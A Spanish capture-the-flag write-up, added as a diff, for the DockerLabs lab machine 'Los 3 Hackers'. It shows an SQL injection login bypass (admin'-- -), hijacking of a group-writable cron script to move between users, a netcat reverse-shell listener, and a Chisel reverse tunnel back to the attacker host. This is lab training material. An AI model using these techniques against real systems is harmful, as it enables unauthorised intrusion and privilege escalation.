@@ -1,0 +1,273 @@
+Los 3 Hackers — DockerLabs
+
+Plataforma: DockerLabs
+Máquina: Los 3 Hackers
+Dificultad: [completar]
+Autor del write-up: S3C
+
+1. Reconocimiento
+
+Comenzamos identificando la dirección IP asignada a la máquina y realizando un reconocimiento de los servicios expuestos.
+
+El objetivo inicial es determinar qué puertos están abiertos y qué servicios pueden ser utilizados como punto de entrada.
+
+nmap -sC -sV -p- <IP>
+
+
+El reconocimiento permite identificar el servicio web que se encuentra expuesto.
+
+2. Enumeración web
+
+Al acceder al servicio HTTP encontramos el panel de autenticación de la aplicación.
+
+Durante las pruebas se observa que existe un rate-limit y un WAF, por lo que los intentos de autenticación e inyección más evidentes son filtrados.
+
+Se probaron diferentes entradas para comprobar cómo procesaba la aplicación los datos proporcionados en el formulario.
+
+Una de las entradas que consiguió modificar el comportamiento de la consulta fue:
+
+admin'-- -
+
+
+Esto es indicativo de una posible SQL Injection en el mecanismo de autenticación.
+
+La razón es que, si la aplicación construye la consulta concatenando directamente la entrada del usuario, la comilla puede cerrar la cadena y -- puede iniciar un comentario SQL.
+
+Conceptualmente, una consulta vulnerable podría tener una estructura similar a:
+
+SELECT * FROM users
+WHERE username = '<usuario>'
+AND password = '<password>';
+
+
+Con una entrada manipulada, parte de la comprobación posterior podría quedar comentada.
+
+Nota: el funcionamiento exacto depende del motor SQL y de cómo esté implementada la consulta en la aplicación.
+
+3. Acceso inicial
+
+Tras conseguir acceso al panel, continuamos enumerando la máquina desde el usuario obtenido.
+
+Una de las comprobaciones importantes fue revisar los procesos en ejecución:
+
+ps aux
+
+
+Entre los procesos apareció:
+
+root ... /usr/sbin/CRON -P
+blackhacker ... /bin/sh -c /opt/maintenance/m.sh
+blackhacker ... /bin/bash /opt/maintenance/m.sh
+
+
+Esto llamó especialmente la atención porque /opt/maintenance/m.sh era ejecutado periódicamente.
+
+4. Enumeración de permisos
+
+Comprobamos los permisos del script:
+
+ls -l /opt/maintenance/m.sh
+
+
+Obtuvimos:
+
+-rwxrwxr-x 1 blackhacker bluehacker 124 Aug 25 01:25 /opt/maintenance/m.sh
+
+
+El dato importante es que el grupo propietario es bluehacker y el archivo tiene permisos de escritura para el grupo.
+
+Por tanto, siendo bluehacker, podemos modificar el script que posteriormente ejecutará el proceso programado.
+
+5. Modificación del script
+
+Abrimos el script:
+
+vim /opt/maintenance/m.sh
+
+
+El contenido original estaba relacionado con tareas de mantenimiento.
+
+Para comprobar el funcionamiento de la ejecución programada se modificó el script y posteriormente se verificó el contenido:
+
+cat /opt/maintenance/m.sh
+
+
+La ejecución del script se realiza bajo el contexto del usuario que aparece en el proceso de CRON:
+
+blackhacker
+
+
+Esto permite avanzar desde bluehacker hacia blackhacker.
+
+6. Reverse shell
+
+Para recibir la conexión desde la máquina de laboratorio se utilizó un listener en Kali:
+
+nc -lvnp 4444
+
+
+Es importante utilizar la dirección de Kali accesible desde el contenedor.
+
+En nuestro entorno Docker, la interfaz docker0 de Kali tenía:
+
+172.17.0.1
+
+
+mientras que el contenedor utilizaba una dirección de la red 172.17.0.0/16.
+
+Por ello, el script se configuró para conectarse al listener de Kali.
+
+Una vez ejecutado nuevamente por la tarea programada, se obtiene una shell correspondiente al contexto desde el que se ejecuta el script.
+
+7. Chisel
+
+Durante la resolución también fue necesario establecer conectividad con servicios internos.
+
+Para ello se utilizó Chisel.
+
+Primero se descargó el binario para Linux x86_64 y se descomprimió:
+
+gunzip chisel_1.11.8_linux_amd64.gz
+chmod +x chisel_1.11.8_linux_amd64
+
+
+En Kali se levantó el servidor:
+
+./chisel_1.11.8_linux_amd64 server --reverse -p 8000
+
+
+El servidor confirmó:
+
+Reverse tunnelling enabled
+Listening on http://0.0.0.0:8000
+
+
+Desde la máquina de laboratorio se ejecutó el cliente:
+
+./chisel_1.11.8_linux_amd64 client 172.17.0.1:8000 R:5000:localhost:5000
+
+
+La conexión se estableció correctamente:
+
+client: Connecting to ws://172.17.0.1:8000
+client: Connected
+
+
+En Kali apareció la sesión correspondiente al túnel:
+
+session#1: tun: proxy#R:5000=>localhost:5000: Listening
+
+
+De esta forma se consiguió exponer desde Kali el servicio interno que escuchaba en el puerto 5000.
+
+8. Escalada de privilegios
+
+Continuamos enumerando los usuarios y procesos de la máquina.
+
+La cadena de privilegios observada durante la explotación fue:
+
+redhacker
+    ↓
+bluehacker
+    ↓
+blackhacker
+    ↓
+root
+
+
+La parte fundamental de la escalada fue identificar el script de mantenimiento y comprobar quién lo ejecutaba mediante CRON:
+
+ps aux | grep '[m]aintenance/m.sh'
+
+
+El proceso mostraba:
+
+blackhacker ... /bin/sh -c /opt/maintenance/m.sh
+blackhacker ... /bin/bash /opt/maintenance/m.sh
+
+
+Esto permitió comprender el flujo de ejecución y aprovechar los permisos de escritura sobre el script.
+
+9. Flags
+
+Una vez conseguido el acceso correspondiente, se buscaron las flags:
+
+find / -name user.txt -o -name root.txt 2>/dev/null
+
+
+Las flags obtenidas fueron:
+
+user.txt
+root.txt
+
+
+No incluyo aquí el contenido de las flags para que el write-up no exponga innecesariamente los valores.
+
+10. Resumen de la cadena de ataque
+
+La resolución puede resumirse de la siguiente manera:
+
+Servicio web
+     │
+     ▼
+Panel de autenticación
+     │
+     ▼
+SQL Injection
+admin'-- -
+     │
+     ▼
+Acceso inicial
+redhacker
+     │
+     ▼
+Enumeración de usuarios/permisos
+     │
+     ▼
+bluehacker
+     │
+     ▼
+/opt/maintenance/m.sh
+     │
+     ▼
+Script modificable por bluehacker
+     │
+     ▼
+CRON
+     │
+     ▼
+blackhacker
+     │
+     ▼
+Escalada de privilegios
+     │
+     ▼
+root
+
+11. Conclusión
+
+La máquina Los 3 Hackers combina varias técnicas habituales en un entorno de pentesting:
+
+Enumeración de servicios.
+SQL Injection en un formulario de autenticación.
+Análisis de procesos y tareas programadas.
+Enumeración de permisos sobre scripts.
+Abuso de un script ejecutado periódicamente.
+Reverse shell.
+Tunneling con Chisel.
+Escalada de privilegios mediante una cadena de usuarios.
+
+Lo más importante durante la resolución fue no centrarse únicamente en obtener una shell, sino continuar enumerando permisos, procesos, tareas programadas y comunicaciones internas después de cada cambio de usuario.
+
+Herramientas utilizadas
+
+Nmap
+Burp Suite
+wget
+Python HTTP Server
+Chisel
+Netcat
+Vim
+ps
+ls
+find
